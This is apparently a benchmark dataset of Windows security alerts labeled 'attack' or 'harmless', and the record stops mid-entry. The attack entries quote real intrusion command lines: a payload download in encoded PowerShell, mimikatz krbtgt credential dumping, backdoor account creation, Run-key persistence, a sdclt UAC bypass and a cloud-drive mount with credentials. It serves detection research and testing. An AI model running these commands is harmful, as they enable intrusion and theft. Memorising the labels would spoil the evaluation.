+  "fields": {
+   "sourceImage": "C:\\Windows\\System32\\csrss.exe",
+   "startModule": "C:\\windows\\System32\\KERNELBASE.dll",
+   "startFunction": "CtrlRoutine",
+   "targetImage": "C:\\Windows\\System32\\lsass.exe"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   953475
+  ],
+  "history": false,
+  "id": "day2-50"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:13:55",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\SearchIndexer.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\SearchIndexer.exe",
+   "grantedAccess": "0x1000",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < SearchIndexer.exe < RPCRT4.dll < combase.dll",
+   "commandLine": "C:\\windows\\system32\\SearchIndexer.exe /Embedding",
+   "user": "NT AUTHORITY\\SYSTEM",
+   "parentImage": "C:\\Windows\\System32\\services.exe",
+   "parentCommandLine": "C:\\windows\\system32\\services.exe",
+   "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+   "grandparentCommandLine": "wininit.exe"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   998116
+  ],
+  "history": true,
+  "id": "day2-51"
+ },
+ {
+  "truth": "attack",
+  "time": "08:18:37",
+  "computer": "PC-2",
+  "windows_event": 1,
+  "level": 12,
+  "rule": 92040,
+  "title": "net1.exe executed a user creation command",
+  "fields": {
+   "user": "corp\\user4",
+   "currentDirectory": "C:\\Users\\user4\\Documents\\",
+   "commandLine": "C:\\windows\\system32\\net1 user /add user5 pamBeesly&lt;3",
+   "image": "C:\\Windows\\System32\\net1.exe",
+   "description": "Net Command",
+   "originalFileName": "net1.exe",
+   "parentCommandLine": "\"C:\\windows\\system32\\net.exe\" user /add user5 pamBeesly&lt;3",
+   "parentImage": "C:\\Windows\\System32\\net.exe",
+   "grandparentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\wsmprovhost.exe -Embedding"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   344243
+  ],
+  "history": true,
+  "id": "day2-52"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:02:19",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Windows\\ImmersiveControlPanel\\SystemSettings.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Windows\\ImmersiveControlPanel\\SystemSettings.exe",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < SHCORE.dll < windows.storage.dll < shell32.dll < twinui.dll",
+   "commandLine": "\"C:\\Windows\\ImmersiveControlPanel\\SystemSettings.exe\" -ServerName:microsoft.windows.immersivecontrolpanel",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "NEWYORK",
+   "Microsoft-Windows-Sysmon/Operational",
+   317409
+  ],
+  "history": true,
+  "id": "day2-53"
+ },
+ {
+  "truth": "attack",
+  "time": "07:59:10",
+  "computer": "PC-1",
+  "windows_event": 11,
+  "level": 15,
+  "rule": 92213,
+  "title": "Executable file dropped in folder commonly used by malware",
+  "fields": {
+   "targetFilename": "C:\\Users\\user2\\AppData\\Local\\Temp\\__PSScriptPolicyTest_z1vfvz5o.vag.ps1",
+   "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "commandLine": "powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAuADEANgA4AC4AMAAuADQAOgA4ADAAOAAwAC8AbQAiACwAIgBtAC4AZQB4AGUAIgApADsAIAAkAFAAcgBvAGMAZQBzAHMASQBuAGYAbwAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBEAGkAYQBnAG4AbwBzAHQAaQBjAHMALgBQAHIAbwBj",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+   "parentCommandLine": "C:\\windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+   "grandparentImage": "C:\\Windows\\System32\\svchost.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   787489
+  ],
+  "history": true,
+  "id": "day2-54"
+ },
+ {
+  "truth": "attack",
+  "time": "08:09:58",
+  "computer": "PC-1",
+  "windows_event": 1,
+  "level": 12,
+  "rule": 92038,
+  "title": "A connection to cloud resource was started by C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "fields": {
+   "user": "corp\\user2",
+   "currentDirectory": "C:\\windows\\system32\\",
+   "commandLine": "\"C:\\windows\\system32\\net.exe\" use y: https://d.docs.live.net/E260BEAE58AE0245 /user:account@example.com Example-Pass1",
+   "image": "C:\\Windows\\System32\\net.exe",
+   "description": "Net Command",
+   "originalFileName": "net.exe",
+   "parentCommandLine": "\"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAIAA9ACAAewAkAHQAcgB1AGUAfQA7ACQATQBTAD0AWwBTAHkAcwB0AGUAbQAuAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAVQBUAEYAOAAuAEcAZQB0AFMAdAByAGkAbgBnACgAWwB",
+   "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "grandparentImage": "C:\\Windows\\System32\\control.exe",
+   "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   944053
+  ],
+  "history": true,
+  "id": "day2-55"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:13:54",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\svchost.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\svchost.exe",
+   "grantedAccess": "0x100000",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < RPCRT4.dll < es.dll < combase.dll",
+   "commandLine": "C:\\windows\\system32\\svchost.exe -k LocalService -p -s EventSystem",
+   "user": "NT AUTHORITY\\LOCAL SERVICE",
+   "parentImage": "C:\\Windows\\System32\\services.exe",
+   "parentCommandLine": "C:\\windows\\system32\\services.exe",
+   "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+   "grandparentCommandLine": "wininit.exe"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   997708
+  ],
+  "history": true,
+  "id": "day2-56"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:25:27",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\wbem\\wmiprvse.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\wbem\\wmiprvse.exe",
+   "grantedAccess": "0x1400",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < cimwin32.dll < framedynos.dll < wmiprvse.exe < RPCRT4.dll < combase.dll",
+   "commandLine": "C:\\windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+   "user": "NT AUTHORITY\\NETWORK SERVICE",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p",
+   "grandparentImage": "C:\\Windows\\System32\\services.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   1048186
+  ],
+  "history": true,
+  "id": "day2-57"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:15:41",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Windows\\System32\\SecurityHealthSystray.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Windows\\System32\\SecurityHealthSystray.exe",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < SHELL32.dll < twinui.dll",
+   "commandLine": "\"C:\\Windows\\System32\\SecurityHealthSystray.exe\" ",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\explorer.exe",
+   "parentCommandLine": "C:\\windows\\Explorer.EXE",
+   "grandparentImage": "C:\\Windows\\System32\\userinit.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\userinit.exe"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   1012705
+  ],
+  "history": true,
+  "id": "day2-58"
+ },
+ {
+  "truth": "attack",
+  "time": "08:04:25",
+  "computer": "PC-4",
+  "windows_event": 8,
+  "level": 12,
+  "rule": 92403,
+  "title": "Local Security Authority Subsystem Service (LSASS) process was accessed by C:\\Windows\\System32\\m.exe, possible code injection for credential dumping",
+  "fields": {
+   "sourceImage": "C:\\Windows\\System32\\m.exe",
+   "targetImage": "C:\\Windows\\System32\\lsass.exe",
+   "commandLine": "\"C:\\Windows\\System32\\m.exe\" privilege::debug \"lsadump::lsa /inject /name:krbtgt\" exit",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\wsmprovhost.exe -Embedding",
+   "grandparentImage": "C:\\Windows\\System32\\svchost.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "NEWYORK",
+   "Microsoft-Windows-Sysmon/Operational",
+   318729
+  ],
+  "history": true,
+  "id": "day2-59"
+ },
+ {
+  "truth": "attack",
+  "time": "07:57:21",
+  "computer": "PC-1",
+  "windows_event": 11,
+  "level": 15,
+  "rule": 92213,
+  "title": "Executable file dropped in folder commonly used by malware",
+  "fields": {
+   "targetFilename": "C:\\Users\\user2\\AppData\\Local\\Temp\\4ke5w11g.dll",
+   "image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+   "commandLine": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\" /noconfig /fullpaths @\"C:\\Users\\user2\\AppData\\Local\\Temp\\4ke5w11g.cmdline\"",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parentCommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" Get-Content '.\\2016_United_States_presidential_election_-_Wikipedia.html' -Stream schemas | IEX",
+   "grandparentImage": "C:\\Windows\\explorer.exe",
+   "grandparentCommandLine": "C:\\windows\\Explorer.EXE"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   783713
+  ],
+  "history": true,
+  "id": "day2-60"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:15:34",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Users\\user2\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Users\\user2\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < wow64.dll < wow64cpu.dll < ntdll.dll+71fdc(wow64) < KERNELBASE.dll+f0e38(wow64) < shcore.dll+27216(wow64) < shcore.dll+26d8b(wow64) < shcore.dll+2475a(wow64) < shcore.dll+20f31(wow64) < windows.storage.dll+1013fc(wow64) < windows.storage.dll+11d653(wow64) < shcore.dll+39215(wow64) < shcore.dll+391a5(wow64) < OneDriveStandaloneUpdater.exe",
+   "commandLine": "C:\\Users\\user2\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k netsvcs -p -s Schedule",
+   "grandparentImage": "C:\\Windows\\System32\\services.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   1008049
+  ],
+  "history": true,
+  "id": "day2-61"
+ },
+ {
+  "truth": "attack",
+  "time": "08:18:20",
+  "computer": "PC-2",
+  "windows_event": 11,
+  "level": 15,
+  "rule": 92213,
+  "title": "Executable file dropped in folder commonly used by malware",
+  "fields": {
+   "targetFilename": "C:\\Users\\user4\\AppData\\Local\\Temp\\__PSScriptPolicyTest_vhvz5xu1.t05.ps1",
+   "image": "C:\\windows\\system32\\wsmprovhost.exe",
+   "commandLine": "C:\\windows\\system32\\wsmprovhost.exe -Embedding",
+   "user": "corp\\user4",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   343553
+  ],
+  "history": true,
+  "id": "day2-62"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:15:37",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Packages\\Plugins\\Microsoft.Azure.Security.IaaSAntimalware\\1.5.5.9\\AntimalwareConfig.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Packages\\Plugins\\Microsoft.Azure.Security.IaaSAntimalware\\1.5.5.9\\AntimalwareConfig.exe",
+   "grantedAccess": "0x1400",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < CorperfmonExt.dll < MSCOREE.DLL < ADVAPI32.dll < mscorlib.ni.dll < System.ni.dll",
+   "commandLine": "\"C:\\Packages\\Plugins\\Microsoft.Azure.Security.IaaSAntimalware\\1.5.5.9\\AntimalwareConfig.exe\" -enable",
+   "user": "NT AUTHORITY\\SYSTEM",
+   "parentImage": "C:\\WindowsAzure\\Packages\\GuestAgent\\WindowsAzureGuestAgent.exe",
+   "parentCommandLine": "\"C:\\WindowsAzure\\Packages\\GuestAgent\\WindowsAzureGuestAgent.exe\"",
+   "grandparentImage": "C:\\Windows\\System32\\services.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   1009538
+  ],
+  "history": true,
+  "id": "day2-63"
+ },
+ {
+  "truth": "attack",
+  "time": "07:59:09",
+  "computer": "PC-1",
+  "windows_event": 1,
+  "level": 12,
+  "rule": 92071,
+  "title": "A powershell process created by WMI executed a base64 encoded command",
+  "fields": {
+   "user": "corp\\user2",
+   "currentDirectory": "C:\\windows\\system32\\",
+   "commandLine": "powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAuADEANgA4AC4AMAAuADQAOgA4ADAAOAAwAC8AbQAiACwAIgBtAC4AZQB4AGUAIgApADsAIAAkAFAAcgBvAGMAZQBzAHMASQBuAGYAbwAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBEAGkAYQBnAG4AbwBzAHQAaQBjAHMALgBQAHIAbwBj",
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "description": "Windows PowerShell",
+   "originalFileName": "PowerShell.EXE",
+   "parentCommandLine": "C:\\windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+   "parentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+   "grandparentImage": "C:\\Windows\\System32\\svchost.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   787306
+  ],
+  "history": true,
+  "id": "day2-64"
+ },
+ {
+  "truth": "attack",
+  "time": "07:58:07",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < PowerShell.exe < KERNEL32.DLL",
+   "commandLine": "\"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAIAA9ACAAewAkAHQAcgB1AGUAfQA7ACQATQBTAD0AWwBTAHkAcwB0AGUAbQAuAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAVQBUAEYAOAAuAEcAZQB0AFMAdAByAGkAbgBnACgAWwB",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\System32\\control.exe",
+   "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+   "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+   "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   786516
+  ],
+  "history": true,
+  "id": "day2-65"
+ },
+ {
+  "truth": "attack",
+  "time": "07:58:07",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < PowerShell.exe < KERNEL32.DLL",
+   "commandLine": "\"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAIAA9ACAAewAkAHQAcgB1AGUAfQA7ACQATQBTAD0AWwBTAHkAcwB0AGUAbQAuAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAVQBUAEYAOAAuAEcAZQB0AFMAdAByAGkAbgBnACgAWwB",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\System32\\control.exe",
+   "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+   "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+   "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   786512
+  ],
+  "history": true,
+  "id": "day2-66"
+ },
+ {
+  "truth": "attack",
+  "time": "08:14:15",
+  "computer": "PC-1",
+  "windows_event": 7,
+  "level": 12,
+  "rule": 92151,
+  "title": "Binary loaded PowerShell automation library - Possible unmanaged Powershell execution by suspicious process",
+  "fields": {
+   "imageLoaded": "C:\\Windows\\assembly\\NativeImages_v4.0.30319_64\\System.Manaa57fc8cc#\\fa56adb2347ed3a045d8f7471018af68\\System.Management.Automation.ni.dll",
+   "signed": "false",
+   "image": "C:\\Windows\\System32\\rundll32.exe",
+   "description": "System.Management.Automation",
+   "originalFileName": "System.Management.Automation.dll",
+   "signatureStatus": "Unavailable",
+   "commandLine": "\"C:\\Windows\\System32\\rundll32.exe\" C:\\Users\\user2\\AppData\\Roaming\\Microsoft\\kxwn.lock,VoidFunc",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\explorer.exe",
+   "parentCommandLine": "C:\\windows\\Explorer.EXE",
+   "grandparentImage": "C:\\Windows\\System32\\userinit.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\userinit.exe"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   1000729
+  ],
+  "history": true,
+  "id": "day2-67"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:05:31",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Program Files\\Microsoft Office\\Root\\Office16\\OUTLOOK.EXE, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Program Files\\Microsoft Office\\Root\\Office16\\OUTLOOK.EXE",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < OUTLOOK.EXE < mso30win32client.dll < mso98win32client.dll",
+   "commandLine": "\"C:\\Program Files\\Microsoft Office\\Root\\Office16\\OUTLOOK.EXE\" -Embedding",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   933191
+  ],
+  "history": true,
+  "id": "day2-68"
+ },
+ {
+  "truth": "attack",
+  "time": "07:55:27",
+  "computer": "PC-1",
+  "windows_event": 4104,
+  "level": 12,
+  "rule": 91844,
+  "title": "Possible addition of new item to Windows startup registry",
+  "fields": {
+   "scriptBlockText": "New-ItemProperty -Force -Path \"HKCU:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" -Name \"WebCache\" -Value \"C:\\windows\\system32\\rundll32.exe $env:appdata\\Microsoft\\kxwn.lock,VoidFunc\"",
+   "scriptBlockId": "8e00ed9f-643f-42a5-ad40-8fcfd0c85749",
+   "messageNumber": "1",
+   "messageTotal": "1",
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "commandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" Get-Content '.\\2016_United_States_presidential_election_-_Wikipedia.html' -Stream schemas | IEX",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\explorer.exe",
+   "parentCommandLine": "C:\\windows\\Explorer.EXE"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-PowerShell/Operational",
+   3560
+  ],
+  "history": true,
+  "id": "day2-69"
+ },
+ {
+  "truth": "attack",
+  "time": "07:58:05",
+  "computer": "PC-1",
+  "windows_event": 13,
+  "level": 12,
+  "rule": 92306,
+  "title": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe added to the registry a subkey associated with UAC bypass by auto-elevated processes",
+  "fields": {
+   "targetObject": "HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108_Classes\\Folder\\shell\\open\\command\\(Default)",
+   "details": "powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAIAA9ACAAewAkAHQAcgB1AGUAfQA7ACQATQBTAD0AWwBTAHkAcwB0AGUAbQAuAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAVQBUAEYAOAAuAEcAZQB0AFMAdAByAGkAbgBnACgAWwBTAHkAc",
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "commandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" Get-Content '.\\2016_United_States_presidential_election_-_Wikipedia.html' -Stream schemas | IEX",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\explorer.exe",
+   "parentCommandLine": "C:\\windows\\Explorer.EXE"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   785607
+  ],
+  "history": true,
+  "id": "day2-70"
+ },
+ {
+  "truth": "attack",
+  "time": "08:18:19",
+  "computer": "PC-2",
+  "windows_event": 7,
+  "level": 12,
+  "rule": 92151,
+  "title": "Binary loaded PowerShell automation library - Possible unmanaged Powershell execution by suspicious process",
+  "fields": {
+   "imageLoaded": "C:\\Windows\\assembly\\NativeImages_v4.0.30319_64\\System.Manaa57fc8cc#\\fa56adb2347ed3a045d8f7471018af68\\System.Management.Automation.ni.dll",
+   "signed": "false",
+   "image": "C:\\Windows\\System32\\wsmprovhost.exe",
+   "description": "System.Management.Automation",
+   "originalFileName": "System.Management.Automation.dll",
+   "signatureStatus": "Unavailable",
+   "commandLine": "C:\\windows\\system32\\wsmprovhost.exe -Embedding",
+   "user": "corp\\user4",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   343533
+  ],
+  "history": true,
+  "id": "day2-71"
+ },
+ {
+  "truth": "harmless",
+  "time": "07:52:37",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\rundll32.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\rundll32.exe",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < shell32.dll < AppXDeploymentExtensions.OneCore.dll < rundll32.exe < KERNEL32.DLL"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   763079
+  ],
+  "history": false,
+  "id": "day2-72"
+ },
+ {
+  "truth": "attack",
+  "time": "07:58:06",
+  "computer": "PC-1",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Windows\\System32\\control.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Windows\\System32\\control.exe",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < SHELL32.dll < control.exe < KERNEL32.DLL",
+   "commandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Windows\\System32\\sdclt.exe",
+   "parentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" ",
+   "grandparentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "grandparentCommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" Get-Content '.\\2016_United_States_presidential_election_-_Wikipedia.html' -Stream schemas | IEX"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   786307
+  ],
+  "history": true,
+  "id": "day2-73"
+ },
+ {
+  "truth": "harmless",
+  "time": "08:15:38",
+  "computer": "PC-1",
